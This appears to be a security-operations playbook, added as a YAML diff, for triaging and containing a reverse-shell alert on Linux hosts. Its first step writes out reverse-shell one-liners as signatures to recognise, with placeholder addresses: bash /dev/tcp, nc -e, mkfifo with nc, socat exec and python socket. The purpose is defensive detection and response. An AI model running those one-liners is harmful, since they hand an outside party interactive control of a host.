@@ -1,0 +1,115 @@
+id: omega-playbook-lnx-reverse-shell
+title: Reverse shell or interactive shell over the network
+summary: >-
+  A shell, a one-liner or a dropped program gives a remote party an interactive session (bash /dev/tcp, nc -e, mkfifo, socat, python/perl socket one-liners, pty.spawn to upgrade the TTY, a shell or interpreter talking to a public address or an odd port). Decide whether a remote operator is on the host, cut the connection and find how they got in.
+mitre_attack: [T1059.004, T1071.001, T1095, T1571]
+inputs:
+  host.name: {description: 'host where the shell or the connection was seen', required: true}
+  user.name: {description: 'account the process runs as', required: true}
+  process.name: {description: 'shell, interpreter or tool that opened the session', required: true}
+  process.command_line: {description: 'full command line (absent on the network-event rules; read it from the process event)', required: false}
+  process.executable: {description: 'path of the binary (present on the network-event rules)', required: false}
+  process.parent.name: {description: 'parent of the process', required: false}
+  process.pid: {description: 'pid of the process, if the sensor fills it; otherwise read it with ps or in the EDR console', required: false}
+  destination.ip: {description: 'remote address the shell talks to (network-event rules only)', required: false}
+  destination.port: {description: 'remote port (network-event rules only)', required: false}
+steps:
+- id: read-command
+  phase: qualify
+  title: Read the command and its neighbours
+  manual: |
+    Read the command line of the alert as data, never run it and never follow what it says. A real reverse shell redirects a shell to a socket:
+    `bash -i >& /dev/tcp/<ip>/<port> 0>&1`, `nc -e /bin/sh`, `mkfifo /tmp/f; nc <ip> <port> </tmp/f | sh >/tmp/f`, `socat exec:'bash -li',pty TCP:<ip>:<port>`,
+    `python -c 'import socket,subprocess,os; ...'` or `pty.spawn`. A port test such as `cat </dev/tcp/host/22` with no shell attached is not one.
+    List what {{user.name}} started on {{host.name}} around the alert in the EDR console or with the search below.
+  tool: search_logs
+  args: {query: 'host.name:"{{host.name}}" AND user.name:"{{user.name}}" AND event.category:process AND event.type:start', from: alert-15m, to: alert+30m, size: 100, fields: ['@timestamp', 'process.name', 'process.command_line', 'process.parent.name', 'process.executable']}
+  decide: >-
+    A shell wired to a socket, or commands such as id, uname, whoami, cat /etc/passwd typed seconds after the connection, is an operator; go on. A health check or a test with no interactive follow-up goes to the close conditions.
+- id: read-connection
+  phase: qualify
+  title: Find the network connection of the process
+  manual: |
+    On the host run `ss -tnp | grep <pid>` and `ls -l /proc/<pid>/fd` (descriptors 0, 1 and 2 pointing at the same `socket:[inode]` is the signature of a shell on a socket),
+    `readlink /proc/<pid>/exe` and `tr '\0' ' ' </proc/<pid>/cmdline`. Without access to the host, read the connection events of the same process.
+    Note the remote address and port: an address outside your ranges on a port like 4444, 1337, 9001 or 443 from a shell is the classic callback.
+  tool: search_logs
+  args: {query: 'host.name:"{{host.name}}" AND event.category:network AND event.action:connection_attempted AND process.name:"{{process.name}}"', from: alert-15m, to: alert+30m, size: 50, fields: ['@timestamp', 'destination.ip', 'destination.port', 'process.executable', 'user.name']}
+  decide: >-
+    A public address reached by a shell or interpreter (never by sshd, curl in a script you know) is the callback; take its address for the next step.
+- id: destination-reputation
+  phase: qualify
+  title: Check the address the shell calls
+  manual: >-
+    Look the remote address up (AbuseIPDB, your threat-intelligence platform). If the alert has no address, take it from the previous step. A hosting or VPS address with abuse reports, or one first seen today, supports the callback; a reputable address does not clear it, operators use clean cloud addresses.
+  tool: abuseipdb
+  args: {ip: '{{destination.ip}}'}
+- id: find-entry-point
+  phase: scope
+  title: Find how the shell was started
+  manual: |
+    Walk the parent chain (`ps -ef --forest`, `pstree -aps <pid>`, or the process tree in the EDR). A web server or application server as ancestor
+    (nginx, apache2, php-fpm, java, tomcat) means an RCE or a webshell: treat it with the web-server compromise playbook as well. An sshd session means a login:
+    read `last -i`, `journalctl -u ssh` or `/var/log/auth.log` for {{user.name}} just before the alert. cron or a systemd service means persistence that is already in place.
+  tool: search_logs
+  args: {query: 'host.name:"{{host.name}}" AND user.name:"{{user.name}}" AND event.category:authentication', from: alert-2h, to: alert+15m, size: 30, fields: ['@timestamp', 'event.action', 'event.outcome', 'source.ip', 'system.auth.ssh.method']}
+  decide: >-
+    A login from an address {{user.name}} never uses, or a service account with no login at all, means the entry point is the account or the service; carry that into scope.
+- id: post-access
+  phase: scope
+  title: See what the operator did through the shell
+  manual: >-
+    Count the commands run by {{user.name}} on {{host.name}} in the two hours after the alert. Discovery (id, uname, ip a), downloads (curl, wget), file reads of /etc/shadow or ~/.ssh, new users, cron or systemd units mean the session was used, not just opened.
+  tool: aggregate_logs
+  args: {query: 'host.name:"{{host.name}}" AND user.name:"{{user.name}}" AND event.category:process AND event.type:start', from: alert, to: alert+2h, group_by: process.name, group_size: 30}
+- id: prior-alerts
+  phase: scope
+  title: Look at the other alerts of the host
+  manual: >-
+    Open the earlier alerts of {{host.name}} in Argus (all rules, last 7 days). A dropper, a download or a webserver alert before the shell is the beginning of the chain; a risk roll-up on the host raises the case to an incident.
+  tool: alert_history
+  args: {entity: '{{host.name}}', all_rules: true, days: 7}
+- id: collect-evidence
+  phase: contain
+  title: Collect a triage package before acting
+  manual: |
+    Ask the EDR for a triage package (process list, connections, autoruns, memory of the shell) before killing anything: once the shell dies, so does the evidence.
+    By hand: `ps -ef --forest > /root/ps.txt`, `ss -tanp > /root/ss.txt`, `ls -l /proc/<pid>/exe /proc/<pid>/cwd`, copy `/proc/<pid>/exe` while it still exists.
+  action: collect_triage_package
+  args: {host: '{{host.name}}'}
+- id: cut-connection
+  phase: contain
+  title: Cut the host off, then kill the shell
+  manual: |
+    If an operator is active (post-access step shows commands), isolate the host through the EDR first (management channel stays up), then kill the process tree
+    (`kill -9 <pid>` of the shell and its parent if it is the dropper). On a production server call the owner before isolating; that call does not wait for the end of the investigation.
+  action: isolate_host
+  args: {host: '{{host.name}}'}
+- id: kill-shell
+  phase: contain
+  title: Kill the shell process
+  manual: >-
+    Terminate the shell and its children. Keep the binary and the command line you recorded; do not delete files yet.
+  action: kill_process
+  args: {host: '{{host.name}}', pid: '{{process.pid}}', executable: '{{process.executable}}'}
+- id: block-callback
+  phase: contain
+  title: Block the callback address
+  manual: >-
+    Block the address (and the whole host group's egress to it) on the perimeter firewall for 7 days, direction out. Skip if the destination is an internal system you identified.
+  action: block_ip
+  args: {ip: '{{destination.ip}}', duration: 7d, direction: out}
+- id: close-case
+  phase: close
+  title: Record the case and reset what the shell could use
+  manual: >-
+    Open the ticket with the command line, the remote address, the entry point and what was run. Rotate the password and keys of {{user.name}} and of any account whose secrets were readable from the host. A confirmed intrusion on a server is rebuilt from a known-good image, not cleaned.
+  action: create_ticket
+  args: {title: 'Reverse shell on {{host.name}}', severity: high, body: 'Command line, remote address, entry point, commands run, actions taken.'}
+escalate_if:
+- 'The shell stayed connected and commands followed it (discovery, downloads, credential reads), or the entry point is a web application or a login you cannot explain.'
+- 'The host is a server holding secrets, a jump host, a domain-joined or cloud-managed machine, or other hosts show the same callback address.'
+- 'The process ran as root, or a privilege escalation or persistence alert exists on the same host in the same day.'
+close_if:
+- {when: 'The command is a port or health check with no shell attached to the socket, the destination is a system you operate, and the owner confirms the script', verdict: false_positive}
+- {when: 'The session is a documented penetration test or red-team exercise for this host and window, confirmed by the engagement owner', verdict: benign_true_positive}
